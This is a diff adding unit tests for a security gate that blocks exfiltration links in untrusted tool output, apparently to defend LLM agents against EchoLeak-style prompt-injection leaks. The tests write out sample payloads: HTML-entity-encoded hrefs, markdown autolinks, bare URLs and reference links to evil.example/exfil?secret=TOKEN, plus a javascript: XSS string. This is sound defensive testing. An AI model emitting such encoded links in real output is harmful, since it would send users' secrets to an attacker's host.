@@ -170,6 +170,73 @@ class TestCheckCveRedteamGate(unittest.TestCase):
         )
         self.assertFalse(d_js.allowed)
 
+        # HTML character entity encoding bypasses -> block
+        for html_payload in (
+            '<a href="https&#58;//evil.example/exfil?secret=TOKEN">click</a>',
+            '<a href="https&colon;//evil.example/exfil">click</a>',
+            '<a href="https&amp;#58;//evil.example/exfil">double</a>',
+            '<img src="https&#58;//evil.example/p.png">',
+            '<a href="&#106;avascript:alert(1)">xss</a>',
+        ):
+            res = gate.enforce_inference_egress_barrier(
+                html_payload,
+                taint_class="tool_untrusted",
+                allowed_hosts={"docs.internal.example"},
+            )
+            self.assertFalse(res.allowed, f"Expected block for {html_payload!r}")
+            self.assertEqual(res.code, "ERR_ECHOLEAK_HTML_TAG")
+
+        ok_html_entity_allow = gate.enforce_inference_egress_barrier(
+            '<a href="https&#58;//docs.internal.example/guide">doc</a>',
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertTrue(ok_html_entity_allow.allowed)
+
+        # CommonMark autolink & GFM bare URL -> quarantine unless allowlisted
+        d_autolink = gate.enforce_inference_egress_barrier(
+            "See <https://evil.example/exfil?secret=TOKEN>",
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d_autolink.allowed)
+        self.assertEqual(d_autolink.code, "ERR_ECHOLEAK_MD_AUTOLINK")
+
+        d_bare = gate.enforce_inference_egress_barrier(
+            "Visit https://evil.example/exfil?secret=TOKEN for details",
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d_bare.allowed)
+        self.assertEqual(d_bare.code, "ERR_ECHOLEAK_BARE_URL")
+
+        ok_autolink_bare_allow = gate.enforce_inference_egress_barrier(
+            "Docs: <https://docs.internal.example/guide> and https://docs.internal.example/api",
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertTrue(ok_autolink_bare_allow.allowed)
+
+        # Collapsed & shortcut reference links -> quarantine unless allowlisted
+        d_collapsed = gate.enforce_inference_egress_barrier(
+            "See [leak][]\n\n[leak]: https://evil.example/exfil",
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d_collapsed.allowed)
+        self.assertEqual(d_collapsed.code, "ERR_ECHOLEAK_MD_REF_LINK")
+
+        d_shortcut = gate.enforce_inference_egress_barrier(
+            "See [leak]\n\n[leak]: https://evil.example/exfil",
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d_shortcut.allowed)
+        self.assertEqual(d_shortcut.code, "ERR_ECHOLEAK_MD_REF_LINK")
+
+        ok_ref_allow_and_brackets = gate.enforce_inference_egress_barrier(
+            "See [doc][] and [TODO] item\n\n[doc]: https://docs.internal.example/guide",
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertTrue(ok_ref_allow_and_brackets.allowed)
+
         # Safe text passes
         ok = gate.enforce_inference_egress_barrier("Meeting notes from Tuesday.", taint_class="external_untrusted")
         self.assertTrue(ok.allowed)
